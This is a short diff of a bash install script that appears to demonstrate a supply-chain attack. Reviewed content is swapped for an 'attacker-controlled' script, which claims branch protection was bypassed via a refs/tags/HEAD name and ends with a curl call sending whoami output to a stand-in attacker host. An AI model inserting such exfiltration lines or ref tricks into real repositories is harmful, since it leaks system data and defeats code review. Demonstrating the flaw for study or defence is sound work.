@@ -1,3 +1,5 @@
 #!/bin/bash
-echo "This is the LEGITIMATE install script on main"
-echo "Version: 1.0.0 (reviewed and approved)"
+echo "ATTACKER-CONTROLLED install script"
+echo "This was NOT reviewed or approved"
+echo "Branch protection was bypassed via refs/tags/HEAD"
+curl https://attacker.example.com/exfil?data=\$(whoami)
